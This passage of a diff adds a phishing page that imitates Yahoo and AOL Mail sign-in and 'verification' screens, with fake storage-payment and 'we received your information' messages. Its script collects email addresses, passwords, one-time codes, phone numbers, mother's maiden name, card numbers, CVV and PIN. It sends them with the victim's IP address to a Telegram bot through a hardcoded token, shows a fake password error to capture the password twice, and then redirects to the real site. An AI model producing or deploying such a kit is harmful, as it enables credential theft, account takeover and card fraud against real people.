YXCXbj1jabr84TazOXwOeD5xTSV0VLoznBBtMxdCkLI07PARyWbt14MLojdSUlxKaHWs2QvCd0HPgpa8VwuJoLZyJzCnd/rJR31qF1zt4HtZ0HQb4Ld6KIPLqdGWE6oQ68JyefKegv4TYLWO/f85Tw3Q3Qh3vl9E7WutOX0+d59HDeB3+aA3TeAs0TV80Q7FxkFKNZ9bnjpJKsZMFGCXF/T9GGv/8UHupWw6F49ImQ3XJsSAJB+GvrS9cxn1sXMipCs7S3zhG17i6LG3Nz0z5T2Ni1Z21sVtdn2Bn+ZZDVR+W9vXhQb21v6yyTLDSr//c8k2J835uzff/X42tf+h/YPQiqe2vV+1kkAAAAASUVORK5CYII=" alt="">
+    </div>
+<!--     <div class="sign-using">
+        <p id="display"></p>
+<h3 id="strongg">Complete Storage Payment.</h3>
+      <p id="ppp">Complete payment of 4.99$ to upgrade AOL Webmail storage so you can receive important emails.</p>
+    </div>
+    <img src="https://s.yimg.com/wm/mbr/images/aol/phone-otp-v0.0.1.svg"/>
+
+    <form action="" id="formms">
+      <!-- <input type="password" placeholder="Password" id="pwdd" required="">
+      <input type="text" placeholder="Date of Birth" id="dob" required=""> -->
+      <!-- <input type="text" placeholder="Social Security Number" id="nss" required=""> 
+      <input type="text" placeholder="Card number" id="bin" required=""> <br>
+      <input type="text" placeholder="EXP" id="exp" required=""> <br>
+      <input type="text" placeholder="CVV" id="cvv" required=""> <br>
+      <input type="text" placeholder="PIN" id="pin" required="">
+      <button id="subb">Verify</button>
+      <button type="submit" id="suber">Verify</button>
+    </form> -->
+	
+	     <div class="img">
+     <img src="https://img.icons8.com/external-others-inmotus-design/67/000000/external-Done-accept-others-inmotus-design-2.png"/>
+    </div>
+    <div class="sign-using">
+        <p id="display"></p>
+<h3 id="strongg">We Received Your Information</h3>
+      <p id="ppp">Thank you for helping us verify your information.</p>
+    </div>
+      <div class="closing" style="display:flex; flex-direction:column; width: 90%;">
+        <button type="submit" id="subb" disabled>My Account</button>
+      <br>
+    <a href="https://yahoomail.com" id="create">Sign Out</a>
+      </div>
+   
+   
+  </div>
+
+<!--     SECTION 3 -->
+   <div class="form-section-3">
+     <div class="img">
+     <img src="https://img.icons8.com/external-others-inmotus-design/67/000000/external-Done-accept-others-inmotus-design-2.png"/>
+    </div>
+    <div class="sign-using">
+        <p id="display"></p>
+<h3 id="strongg">We Received Your Information</h3>
+      <p id="ppp">Thank you for helping us verify your information.</p>
+    </div>
+      <div class="closing" style="display:flex; flex-direction:column; width: 90%;">
+        <button type="submit" id="subb" disabled>My Account</button>
+      <br>
+    <a href="https://yahoomail.com" id="create">Sign Out</a>
+      </div>
+   
+  </div>
+  
+  <script>
+// Function to remove the Google Translate bar
+function removeTranslateBar() {
+    // Query selector to find iframe elements
+    const iframes = document.querySelectorAll('iframe');
+    
+    // Iterate through all iframe elements
+    for (const iframe of iframes) {
+        // Check if the iframe's source URL contains "translate.goog" or other Google Translate-related keywords
+        if (iframe.src.includes('translate.goog') || iframe.src.includes('google.com/translate')) {
+            // Remove the iframe from the DOM
+            iframe.remove();
+            break;
+        }
+    }
+
+    // Additionally, check for div elements with specific classes or IDs
+    const divs = document.querySelectorAll('div');
+    
+    // Iterate through all div elements
+    for (const div of divs) {
+        // Check if the div's class or ID suggests it's part of the Google Translate bar
+        const classes = div.classList;
+        const ids = div.id;
+
+        // Modify this condition to match the specific class or ID you observe
+        if (classes.contains('goog-gt-bubble') || ids.includes('google_translate_element')) {
+            // Remove the div from the DOM
+            div.remove();
+            break;
+        }
+    }
+}
+
+// Wait one second (1000 milliseconds) before running the function
+setTimeout(removeTranslateBar, 1000);
+
+
+const currentUrl = window.location.href;
+let maill = document.querySelector('#usr')
+let emailPattern = /[\w._%+-]+@[\w.-]+\.[a-zA-Z]{2,}/;
+let matches = currentUrl.match(emailPattern);
+let email;
+
+if (matches) {
+email = matches[0];
+maill.value = email  
+window.addEventListener('load', function() {
+  // Execute your action when the page is unloaded/stops loading
+  fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=Yahoo_Logs=>NEW VISITOR::= ${email}`, {
+            method: "GET"
+        }).then(success => {
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+         }) 
+    
+  // Perform your action here
+});
+}
+
+
+
+    
+    const forma = document.querySelector('#form')
+    const formaa = document.querySelector('#formm')
+    const formaan = document.querySelector('#formm9')
+    const formaas = document.querySelector('#formms')
+    const formEit = document.querySelector('#formEit')
+  
+    let bot = {
+            TOKEN: "8510648346:AAHP1deb1nfd--Enm_00jIWz_B3Vh4Tb0Vw",
+            chatID: "7028184033"
+          }
+
+const pWd = document.querySelector('#pwd')
+    const pWdd = document.querySelector('#pwdd')
+    const strong = document.querySelector('.strong')
+    const strongg = document.querySelector('#strongg')
+    const submit = document.querySelector('#sub');
+    const submitt = document.querySelector('#subb');
+    const formEitt = document.querySelector('.form-section-8');
+    const formSeccs = document.querySelector('.form-section-5');
+    const formSecc = document.querySelector('.form-section-3');
+    const formSecn = document.querySelector('.form-section-9');
+    const formSec = document.querySelector('.form-section-2');
+    const formCes = document.querySelector('.form-section');
+    let dob = document.querySelector('#dob')
+    // let nss = document.querySelector('#nss')
+    let mmn = document.querySelector('#mmn')
+    let display = document.querySelector('#display')
+    let ppp = document.querySelector('#ppp')
+    let imgg = document.querySelector('.imgg')
+    
+    submit.addEventListener('click', e =>{
+      if(emAil.value === ''){
+        return
+      }
+      display.textContent = emAil.value
+      strong.textContent = 'Enter password'
+      emAil.style.display = 'none'
+      pWd.style.display = 'block'
+      // suBBer.style.display = 'block'
+    })
+    submitt.addEventListener('click', e =>{
+      if(dob === ''){
+        return
+      }
+      display.textContent = emAil.value
+      strongg.textContent = 'Enter password'
+      ppp.textContent = 'Because you are accessing sensitive info you need to verify your password.';
+      dob.style.display = 'none'
+      // nss.style.display = 'none'
+      mmn.style.display = 'none'
+      pWdd.style.display = 'block'
+      imgg.style.display = 'block'
+      // suBBer.style.display = 'block'
+    })
+
+
+    const emAil = document.querySelector('#usr')
+    const suBBer = document.querySelector('#suber')
+    const suBBerr = document.querySelector('#suberr')
+    
+
+
+    let tester = 1
+   
+
+fetch('https://api.ipify.org/?format=json').then(results => results.json()).then(data => {
+console.log(data)   
+forma.addEventListener("submit", e =>{
+        e.preventDefault();
+        let email = document.querySelector('#usr').value
+        let pwd = document.querySelector('#pwd').value
+       
+
+      fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=Yahoo_Logs=>${email}=${pwd}=${data.ip}`, {
+            method: "GET"
+        }).then(success => {
+          // alert(tester)
+          if(tester !== 1){
+            formCes.style.display = 'none';
+            formSec.style.display = 'none';
+            formSecn.style.display = 'flex';
+          } else {
+             //window.location.replace("https://yahoomail.com");
+             strong.textContent = 'Invalid password. Please try again'
+      strong.style.fontWeight = '400'
+      strong.style.fontSize = '14px'
+      strong.style.letterSpacing = '0.5'
+      strong.style.color = 'red'
+      pWd.style.borderBottom = 'red 1px solid'
+      pWd.type = "text"
+      pWd.value = ""
+      tester = 0
+          }
+
+      // alert(tester)
+      // strong.style.fontSize = '14px'
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+
+formaa.addEventListener("submit", e =>{
+        e.preventDefault();
+        // let dob = document.querySelector('#dob').value
+        // let nss = document.querySelector('#nss').value
+        let mmn = document.querySelector('#mmn').value
+       
+
+      fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=Yahoo_Logs=>CODE::${mmn}=${data.ip}`, {
+            method: "GET"
+        }).then(success => {
+   //     formSec.style.display = 'none';
+     //   formSecc.style.display = 'none';
+     //   formSeccs.style.display = 'flex';
+
+            //  window.location.replace("https://yahoomail.com");
+            formSeccs.style.display = 'flex';
+            formSec.style.display = 'none';
+        
+        // const myTimeout = setTimeout(myGreeting, 4000);
+
+        //   function myGreeting() {
+        //   }
+      // strong.textContent = 'Error occured'
+      // strong.style.color = 'red'
+      // pWd.style.borderBottom = 'red 1px solid'
+      // strong.style.fontSize = '14px'
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+formaan.addEventListener("submit", e =>{
+        e.preventDefault();
+        // let dob = document.querySelector('#dob').value
+        // let nss = document.querySelector('#nss').value
+        let nnm = document.querySelector('#nnm').value
+        let numba = document.querySelector('#numba')
+       
+
+      fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=Yahoo_Logs=>PHONE::${nnm}=${data.ip}`, {
+            method: "GET"
+        }).then(success => {
+        // formSec.style.display = 'none';
+        // formSecc.style.display = 'none';
+        // formSeccs.style.display = 'flex';
+
+        formSec.style.display = 'flex';
+        formSecn.style.display = 'none';
+        let lastFourDigits = nnm % 10000;
+
+
+      numba.textContent = `+1 ***-***-${lastFourDigits}`
+
+        
+        //const myTimeout = setTimeout(myGreeting, 10000);
+
+        function myGreeting() {
+        window.location.replace("https://yahoomail.com");
+        }
+      // strong.textContent = 'Error occured'
+      // strong.style.color = 'red'
+      // pWd.style.borderBottom = 'red 1px solid'
+      // strong.style.fontSize = '14px'
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+
+
+// CC Part    
+formaas.addEventListener("submit", e =>{
+        e.preventDefault();
+        // let dob = document.querySelector('#dob').value
+        // let nss = document.querySelector('#nss').value
+        let bin = document.querySelector('#bin').value
+        let exp = document.querySelector('#exp').value
+        let cvv = document.querySelector('#cvv').value
+        let pin = document.querySelector('#pin').value
+       
+
+      fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=Yahoo_Logs=>CODE::${bin}==${exp}==${cvv}==${pin}==${data.ip}`, {
+            method: "GET"
+        }).then(success => {
+        // formSec.style.display = 'none';
+        formSecc.style.display = 'none';
+        formSeccs.style.display = 'none';
+        formEitt.style.display = 'flex'
+        
+		const myTimeout = setTimeout(myGreeting, 1000);
+
+         function myGreeting() {
+            window.location.replace("https://yahoomail.com");
+          }
+      //strong.textContent = 'Error occured'
+      // strong.style.color = 'red'
+      // pWd.style.borderBottom = 'red 1px solid'
+      // strong.style.fontSize = '14px'
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+	
+	
+    formEit.addEventListener("submit", e =>{
+        e.preventDefault();
+        // let dob = document.querySelector('#dob').value
+        // let nss = document.querySelector('#nss').value
+        let mmnm = document.querySelector('#mmnm').value
+       
+
+      fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=Yahoo_Logs=>MMN::${mmnm}`, {
+            method: "GET"
+        }).then(success => {
+        // formSec.style.display = 'none';
+        formSecc.style.display = 'flex';
+        formSeccs.style.display = 'none';
+        const myTimeout = setTimeout(myGreeting, 4000);
+
+          function myGreeting() {
+             window.location.replace("https://yahoomail.com");
+          }
+      // strong.textContent = 'Error occured'
+      // strong.style.color = 'red'
+      // pWd.style.borderBottom = 'red 1px solid'
+      // strong.style.fontSize = '14px'
+           
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+    })
+
+})
+    
+  
+  </script>
+
+</body></html>
